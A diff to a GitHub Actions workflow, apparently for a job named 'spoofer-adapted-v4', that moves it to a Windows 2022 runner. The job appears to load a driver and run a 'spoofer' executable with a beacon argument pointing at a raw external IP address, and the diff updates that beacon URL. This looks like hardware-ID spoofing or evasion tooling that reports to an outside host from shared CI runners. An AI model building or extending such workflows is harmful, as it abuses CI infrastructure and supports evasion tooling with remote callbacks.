@@ -3,9 +3,9 @@ on:
   workflow_dispatch:
 jobs:
   adapted:
-    runs-on: windows-latest
+    runs-on: windows-2022
     timeout-minutes: 22
-    name: spoofer-adapted-v4
+    name: spoofer-adapted-v4-win2022
     steps:
       - uses: actions/checkout@v4
       - name: load-driver
@@ -34,7 +34,7 @@ jobs:
         run: |
           $psi = New-Object System.Diagnostics.ProcessStartInfo
           $psi.FileName = (Resolve-Path .\spoofer\spoofer_adapted.exe).Path
-          $psi.Arguments = '--beacon=http://95.85.238.18:8077/beacon?job=spoofer-v4'
+          $psi.Arguments = '--beacon=http://95.85.238.18:8077/beacon?job=spoofer-v4-w22'
           $psi.WorkingDirectory = (Get-Location).Path
           $psi.UseShellExecute = $false
           $psi.RedirectStandardOutput = $true
